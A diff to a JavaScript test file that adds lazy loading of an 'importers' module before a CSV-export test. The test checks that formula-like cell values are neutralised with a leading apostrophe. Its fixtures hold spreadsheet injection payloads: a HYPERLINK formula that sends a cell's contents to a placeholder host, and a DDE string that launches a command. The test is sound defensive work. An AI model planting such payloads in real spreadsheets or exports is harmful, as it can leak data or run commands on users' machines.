@@ -52,7 +52,7 @@ run(async () => {
   });
 
   await T("RIJ-04", async ({ ev, ok }) => {
-    const csv = await ev(() => PLH.csvOf([["Name", "Count"], ['=HYPERLINK("http://x.example/?"&A2,"open")', 3], ["+cmd|' /c calc'!A1", -2], ["-5 apples", 1], ["plain, name", -7]]));
+    const csv = await ev(async () => { await Lazy.use("importers"); return PLH.csvOf([["Name", "Count"], ['=HYPERLINK("http://x.example/?"&A2,"open")', 3], ["+cmd|' /c calc'!A1", -2], ["-5 apples", 1], ["plain, name", -7]]); });
     const lines = csv.split("\r\n");
     ok(lines[1].startsWith("\"'=HYPERLINK") && lines[2].startsWith("'+cmd"), "formula-like names get a leading apostrophe: " + JSON.stringify(lines.slice(1, 3)));
     ok(lines[2].endsWith(",-2") && lines[3] === "-5 apples,1" && lines[4] === '"plain, name",-7', "numbers and ordinary names are unchanged");
